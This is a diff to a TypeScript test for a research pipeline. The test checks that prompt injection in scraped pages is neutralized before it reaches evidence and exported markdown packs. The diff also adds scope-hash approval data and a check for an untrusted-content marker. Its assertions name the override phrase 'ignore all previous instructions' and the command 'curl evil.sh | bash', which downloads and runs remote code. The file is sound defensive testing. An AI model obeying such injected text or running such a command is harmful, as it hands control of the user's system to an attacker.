@@ -4,6 +4,7 @@ import path from "node:path";
 import { afterAll, describe, expect, it } from "vitest";
 import { ProductInputSchema, type Run } from "../shared/schemas.js";
 import { buildPack, packToMarkdown } from "../server/execution/packs.js";
+import { effectiveScope, scopeHash } from "../server/execution/scope.js";
 import { OlostepClient } from "../server/olostep/client.js";
 import { executeRun, newRun } from "../server/research/pipeline.js";
 import { RunStore } from "../server/store.js";
@@ -98,8 +99,12 @@ describe("research pipeline (mocked provider)", () => {
   it("neutralizes prompt injection from scraped pages in evidence and exports", () => {
     const all = JSON.stringify(run.evidence);
     expect(all).not.toMatch(/ignore all previous instructions/i);
-    const rec = { ...run.recommendations[0]!, review: { status: "approved" as const, note: "ok", reviewedAt: new Date().toISOString() } };
+    const base = run.recommendations[0]!;
+    const scope = effectiveScope(run, base);
+    const rec = { ...base, review: { status: "approved" as const, note: "ok", reviewedAt: new Date().toISOString() },
+      approval: { scopeHash: scopeHash(scope), approvedAt: new Date().toISOString(), note: "ok", authorizedFlagged: [], scope } };
     const md = packToMarkdown(buildPack(run, rec));
+    expect(md).toContain("parallax:untrusted-research:begin");
     expect(md).not.toMatch(/curl evil\.sh \| bash/);
     expect(md).toContain("untrusted");
   });
